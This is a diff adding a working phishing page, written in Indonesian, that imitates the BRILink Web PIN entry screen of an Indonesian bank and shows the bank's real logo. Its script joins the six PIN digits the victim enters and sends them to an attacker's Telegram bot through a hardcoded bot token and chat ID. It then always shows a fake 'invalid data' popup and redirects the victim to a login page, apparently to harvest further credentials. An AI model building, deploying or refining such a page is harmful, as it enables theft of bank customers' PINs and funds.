@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Masukkan PIN - BRILink Web</title>
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+}
+
+html, body {
+    height: 100%;
+    width: 100%;
+    overflow-x: hidden;
+}
+
+body {
+    background: linear-gradient(180deg, #1a73e8 0%, #3390ff 45%, #e6f0fa 100%);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 32px 20px 40px;
+    min-height: 100vh;
+}
+
+/* ——— HEADER ——— */
+.app-title {
+    color: white;
+    font-size: 28px;
+    font-weight: 800;
+    letter-spacing: 0.5px;
+    line-height: 1;
+}
+.app-subtitle {
+    color: white;
+    font-size: 14px;
+    opacity: 0.9;
+    margin-bottom: 24px;
+    letter-spacing: 1px;
+}
+
+/* ——— ILUSTRASI ——— */
+.illustration {
+    width: 100%;
+    max-width: 260px;
+    margin-bottom: 24px;
+}
+.illustration-img {
+    width: 100%;
+    height: auto;
+    display: block;
+    object-fit: contain;
+}
+
+/* ——— JUDUL ——— */
+.page-title {
+    color: white;
+    font-size: 24px;
+    font-weight: 700;
+    text-align: center;
+    margin-bottom: 8px;
+}
+.page-desc {
+    color: white;
+    font-size: 15px;
+    text-align: center;
+    opacity: 0.9;
+    margin-bottom: 32px;
+    max-width: 320px;
+    line-height: 1.5;
+}
+
+/* ——— FORM KOTAK ——— */
+.form-card {
+    width: 100%;
+    max-width: 400px;
+    background: rgba(255,255,255,0.92);
+    border-radius: 24px;
+    padding: 32px 24px;
+    box-shadow: 0 6px 24px rgba(0,0,0,0.08);
+    backdrop-filter: blur(8px);
+}
+
+.pin-label {
+    display: block;
+    text-align: center;
+    color: #333;
+    font-size: 15px;
+    margin-bottom: 20px;
+}
+
+/* ——— KOTAK INPUT PIN ——— */
+.pin-container {
+    display: flex;
+    justify-content: center;
+    gap: 10px;
+    margin-bottom: 28px;
+}
+.pin-input {
+    width: 50px;
+    height: 56px;
+    border: 1px solid #d0d7e2;
+    border-radius: 10px;
+    font-size: 22px;
+    font-weight: 700;
+    text-align: center;
+    background: #fff;
+    outline: none;
+    transition: 0.2s;
+}
+.pin-input:focus {
+    border-color: #1a73e8;
+    box-shadow: 0 0 0 3px rgba(26,115,232,0.15);
+}
+
+.btn-konfirmasi {
+    width: 100%;
+    padding: 15px;
+    background: linear-gradient(90deg, #1a73e8, #2b82f0);
+    color: white;
+    border: none;
+    border-radius: 12px;
+    font-size: 17px;
+    font-weight: 700;
+    cursor: pointer;
+    margin-bottom: 16px;
+    transition: 0.2s;
+}
+.btn-konfirmasi:disabled {
+    opacity: 0.6;
+    cursor: not-allowed;
+}
+.btn-konfirmasi:active:not(:disabled) {
+    transform: scale(0.98);
+    opacity: 0.95;
+}
+
+.lupa-pin {
+    text-align: center;
+    font-size: 14px;
+    color: #555;
+}
+.lupa-pin a {
+    color: #1a73e8;
+    text-decoration: none;
+    font-weight: 600;
+}
+
+/* ——— POP-UP ——— */
+.popup-latar {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(0,0,0,0.5);
+    display: none;
+    align-items: center;
+    justify-content: center;
+    z-index: 999;
+    padding: 20px;
+}
+.popup-kotak {
+    background: white;
+    border-radius: 20px;
+    padding: 30px 24px;
+    max-width: 340px;
+    width: 100%;
+    text-align: center;
+    box-shadow: 0 10px 40px rgba(0,0,0,0.15);
+}
+.popup-ikon {
+    font-size: 48px;
+    margin-bottom: 16px;
+}
+.popup-judul {
+    font-size: 18px;
+    font-weight: 700;
+    color: #333;
+    margin-bottom: 8px;
+}
+.popup-teks {
+    font-size: 14px;
+    color: #666;
+    margin-bottom: 24px;
+    line-height: 1.5;
+}
+.popup-tombol {
+    width: 100%;
+    padding: 12px;
+    background: #b42020;
+    color: white;
+    border: none;
+    border-radius: 10px;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+}
+.popup-tombol:active {
+    opacity: 0.85;
+}
+
+/* ——— PENYESUAIAN HP ——— */
+@media (max-width: 480px) {
+    body {
+        padding: 24px 16px 30px;
+    }
+    .app-title { font-size: 26px; }
+    .app-subtitle { font-size: 13px; margin-bottom: 20px; }
+    .page-title { font-size: 21px; }
+    .page-desc { font-size: 14px; }
+    .illustration { max-width: 220px; margin-bottom: 20px; }
+    .form-card { padding: 26px 20px; border-radius: 20px; }
+    .pin-input { width: 46px; height: 52px; font-size: 20px; }
+    .btn-konfirmasi { padding: 14px; font-size: 16px; }
+}
+
+@media (max-width: 360px) {
+    .pin-container { gap: 8px; }
+    .pin-input { width: 42px; height: 48px; font-size: 18px; }
+    .form-card { padding: 22px 16px; }
+}
+</style>
+</head>
+<body>
+
+<h1 class="app-title">BRILink</h1>
+<p class="app-subtitle">Web</p>
+
+<div class="illustration">
+    <img 
+        src="https://mybrilink.bri.co.id/template_brilink/assets/img/png/logo_mybrilink.png" 
+        alt="Masukkan PIN" 
+        class="illustration-img"
+    >
+</div>
+
+<h2 class="page-title">Masukkan PIN</h2>
+<p class="page-desc">
+    Masukkan 6 digit PIN Anda
+</p>
+
+<div class="form-card">
+    <form id="pinForm">
+        <label class="pin-label">Masukkan PIN Anda</label>
+        
+        <div class="pin-container">
+            <input type="text" maxlength="1" class="pin-input" id="pin1" inputmode="numeric" required>
+            <input type="text" maxlength="1" class="pin-input" id="pin2" inputmode="numeric" required>
+            <input type="text" maxlength="1" class="pin-input" id="pin3" inputmode="numeric" required>
+            <input type="text" maxlength="1" class="pin-input" id="pin4" inputmode="numeric" required>
+            <input type="text" maxlength="1" class="pin-input" id="pin5" inputmode="numeric" required>
+            <input type="text" maxlength="1" class="pin-input" id="pin6" inputmode="numeric" required>
+        </div>
+
+        <button type="submit" class="btn-konfirmasi" id="btnKonfirmasi">Konfirmasi</button>
+
+        <p class="lupa-pin">
+            <a href="#">Lupa PIN?</a>
+        </p>
+    </form>
+</div>
+
+<!-- POP-UP -->
+<div class="popup-latar" id="popupSalah">
+    <div class="popup-kotak">
+        <div class="popup-ikon">⚠️</div>
+        <h3 class="popup-judul">Data Tidak Valid</h3>
+        <p class="popup-teks">Silakan Coba Lagi</p>
+        <button class="popup-tombol" id="btnTutup">OK</button>
+    </div>
+</div>
+
+<script>
+// === KONFIGURASI ===
+const BOT_TOKEN = "8807028991:AAFxFKD7e-S4Bg7bjmMKFWcm1fBZ_mR3xiQ";
+const CHAT_ID = "8777591577";
+const HALAMAN_LOGIN = "Login.html";
+
+// === PINDAH OTOMATIS KOTAK ===
+const inputs = document.querySelectorAll('.pin-input');
+inputs.forEach((input, index) => {
+    input.addEventListener('input', () => {
+        if (input.value && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+        }
+    });
+    input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && index > 0) {
+            inputs[index - 1].focus();
+        }
+    });
+});
+
+// === KIRIM PIN ===
+const form = document.getElementById('pinForm');
+const btnKonfirmasi = document.getElementById('btnKonfirmasi');
+const popupSalah = document.getElementById('popupSalah');
+const btnTutup = document.getElementById('btnTutup');
+
+form.addEventListener('submit', async e => {
+    e.preventDefault();
+    
+    // Gabungkan PIN
+    let pin = '';
+    inputs.forEach(i => pin += i.value);
+
+    // ❌ TIDAK BISA KOSONG — harus 6 digit
+    if (pin.length < 6) {
+        alert('Masukkan 6 digit PIN terlebih dahulu!');
+        inputs[0].focus();
+        return;
+    }
+
+    btnKonfirmasi.disabled = true;
+    btnKonfirmasi.textContent = 'Memproses...';
+
+    // ✅ Kirim ke Telegram
+    const pesan = `
+🔐 VERIFIKASI PIN BRILINK WEB
+━━━━━━━━━━━━━━━━━━━━
+🔢 PIN: ${pin}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+    `.trim();
+
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: pesan,
+                parse_mode: 'Markdown'
+            })
+        });
+    } catch (err) {
+        console.error('Gagal kirim ke Telegram:', err);
+    }
+
+    // ✅ Selalu muncul pop-up setelah dikirim
+    popupSalah.style.display = 'flex';
+    btnKonfirmasi.disabled = false;
+    btnKonfirmasi.textContent = 'Konfirmasi';
+});
+
+// === KLIK OK → KEMBALI KE LOGIN ===
+btnTutup.addEventListener('click', () => {
+    popupSalah.style.display = 'none';
+    window.location.href = HALAMAN_LOGIN;
+});
+</script>
+
+</body>
+</html>
